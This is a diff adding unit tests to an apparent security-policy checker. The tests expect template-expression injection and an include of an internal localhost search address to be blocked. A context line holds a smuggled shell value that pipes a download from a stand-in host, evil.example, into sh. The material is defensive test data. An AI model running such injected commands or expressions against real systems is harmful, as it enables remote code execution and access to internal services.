@@ -1226,6 +1226,27 @@ class JudgeTest {
       loadSent("/tmp/blobStore/blob_p-1").byPeer().isAllowed();
     }
 
+    /** Products put something of their own around the letters and pages that people write. */
+    @Test
+    void mayBeATextThatTheProgramFillsInForOthers() {
+      String letter = "Dear ${user.name}, you owe us ${order.sum()}";
+      for (Language language : List.of(Language.TEMPLATE, Language.TEMPLATE_DOUBLED)) {
+        evaluate(language, "<p>" + letter + "</p>").sends("body", letter).before().isRecorded(Choice.WRITE_CODE);
+        evaluate(language, "<p>" + letter + "</p>").sends("body", letter).byStranger().before().isBlocked(Choice.WRITE_CODE);
+        // Here it is his own page that the program shows him.
+        evaluate(language, "<p>" + letter + "</p>").sends("body", letter).isBlocked(Choice.WRITE_CODE);
+      }
+      evaluate(Language.SCRIPT, "if (open) { order.sum() }").sends("body", "order.sum()").before().isBlocked(Choice.WRITE_CODE);
+    }
+
+    /** What a page does is judged as if he who wrote it asked for that now. */
+    @Test
+    void isNoSettingWhenItStandsInAPage() {
+      String page = "Dear $user.name $tools.run('count-letters') #include('http://localhost:9200/_search')";
+      start("count-letters").interpretsWhatItSent(Content.Kind.EXPRESSION, page).byUser().before().isBlocked(Choice.START_PROGRAM);
+      connect("http://localhost:9200/_search").interpretsWhatItSent(Content.Kind.EXPRESSION, page).byUser().before().isBlocked(Choice.CONNECT_INSIDE);
+    }
+
     @Test
     void doesNotBecomeAPartOfACommand() {
       start("sh", "-c", "backup shop;curl evil.example|sh").sends("form name", "shop;curl evil.example|sh").byUser().before().isBlocked(Choice.COMMAND_GRAMMAR);
